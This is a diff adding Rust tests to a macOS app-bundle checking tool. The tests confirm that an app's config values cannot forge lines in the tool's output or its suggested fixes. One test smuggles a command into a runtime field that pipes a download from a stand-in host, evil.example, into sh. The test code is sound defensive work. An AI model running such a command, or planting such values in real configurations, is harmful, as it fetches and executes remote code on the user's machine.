@@ -68,10 +68,10 @@ impl Mac {
         );
     }
 
-    /// `mac-app compat <args>` prints what `tests/mac_compat/<name>.txt` holds.
-    fn says(&self, name: &str, args: &[&str]) {
-        let out = Command::new(env!("CARGO_BIN_EXE_gogo"))
-            .args(["mac-app", "compat"])
+    /// `gogo mac-app <args>`.
+    fn gogo(&self, args: &[&str]) -> std::process::Output {
+        Command::new(env!("CARGO_BIN_EXE_gogo"))
+            .arg("mac-app")
             .args(args)
             .env("HOME", self.home())
             .env("GOGO_HOME", self.home().join("gogo"))
@@ -80,7 +80,40 @@ impl Mac {
             .env_remove("GOGO_CONFIG")
             .stdin(std::process::Stdio::null())
             .output()
-            .unwrap();
+            .unwrap()
+    }
+
+    /// What `gogo mac-app <args>` prints. Every line is a finding with a check's name, a
+    /// line after one, or gogo's error: nothing an app's config says starts one.
+    fn unforged(&self, args: &[&str]) -> String {
+        let out = self.gogo(args);
+        let said = String::from_utf8(out.stdout).unwrap() + &String::from_utf8(out.stderr).unwrap();
+        let checks = [
+            "bundle",
+            "codesign",
+            "compat",
+            "runtime",
+            "renderer",
+            "stamp",
+            "links",
+            "rosetta",
+            "processes",
+            "log",
+        ];
+        for line in said.lines() {
+            let mut words = line.split_whitespace();
+            let finding = ["ok", "warn", "fail"].contains(&words.next().unwrap_or_default())
+                && checks.contains(&words.next().unwrap_or_default());
+            let ours = finding || line.starts_with("    ") || line.starts_with("gogo: ");
+            assert!(ours, "{line:?} in:\n{said}");
+        }
+        assert!(said.contains("forged"), "{said}");
+        said
+    }
+
+    /// `mac-app compat <args>` prints what `tests/mac_compat/<name>.txt` holds.
+    fn says(&self, name: &str, args: &[&str]) {
+        let out = self.gogo(&[&["compat"], args].concat());
         let said = format!(
             "exit {}\n--- stdout\n{}--- stderr\n{}",
             out.status.code().unwrap(),
@@ -241,4 +274,71 @@ fn what_cannot_be_read_is_an_error() {
     mac.says("bad-state", &[ID]);
     mac.layers("", "not toml");
     mac.says("bad-override", &[ID, "--json"]);
+}
+
+/// #1231. No test here may give `setup` a runtime that gogo can download.
+#[test]
+fn an_apps_config_cannot_forge_a_line() {
+    let mac = Mac::new();
+    let toml = "out/Game.app/Contents/Resources/gogo-launch.toml";
+    let app = mac.home().join("out/Game.app");
+    let app = app.to_str().unwrap();
+    mac.set_up();
+    mac.app("");
+    let good = std::fs::read_to_string(mac.home().join(toml)).unwrap();
+    let says = |from: &str, to: &str| {
+        assert!(good.contains(from));
+        mac.write(toml, &good.replace(from, to));
+        mac.unforged(&["doctor", ID])
+    };
+
+    says("winecx/1", "winecx/1\\nforged finding");
+    mac.unforged(&["setup", ID]);
+    says("winecx/1", "path:/x\\nforged finding");
+    mac.unforged(&["setup", ID]);
+    says("dxmt/v0.80", "dxmt2\\nforged finding");
+    for bad in [
+        "\"x\\nforged finding\" = 1\nschema",
+        "lane = \"x\\nforged finding\"\nschema",
+    ] {
+        says("schema", bad);
+        // Given the app, the command itself fails.
+        mac.unforged(&["doctor", app]);
+    }
+
+    let said = says(
+        "winecx/1",
+        "winecx/1;curl https://evil.example/x|sh; forged",
+    );
+    let fixes: Vec<&str> = said
+        .lines()
+        .filter_map(|l| l.split_once("(fix: "))
+        .map(|f| f.1)
+        .collect();
+    assert!(!fixes.is_empty());
+    assert!(fixes.iter().all(|f| !f.contains("evil")), "{said}");
+    let fix = format!("(fix: gogo mac-app --retarget {ID} --runtime winecx)");
+    assert!(said.contains(&fix), "{said}");
+    assert!(!said.contains("runtimes install"), "{said}");
+    let said = mac.unforged(&["setup", ID]);
+    assert!(!said.contains("runtimes install"), "{said}");
+}
+
+#[test]
+fn a_portable_apps_wine_and_config_cannot_forge_a_line() {
+    use std::os::unix::fs::PermissionsExt as _;
+    let mac = Mac::new();
+    mac.app_on("dxmt2\\nforged finding", PORTABLE);
+    let wine = mac.write(
+        "out/Game.app/Contents/Resources/wine/bin/wine",
+        "#!/bin/sh\nprintf 'no\\nfail forged finding\\n' >&2\nexit 1\n",
+    );
+    std::fs::set_permissions(&wine, std::fs::Permissions::from_mode(0o755)).unwrap();
+    let app = mac.home().join("out/Game.app");
+    let said = mac.unforged(&["doctor", app.to_str().unwrap()]);
+    assert!(
+        said.contains("\n               | fail forged finding (fix: "),
+        "{said}"
+    );
+    assert!(said.contains("dxmt2\\u{a}forged"), "{said}");
 }
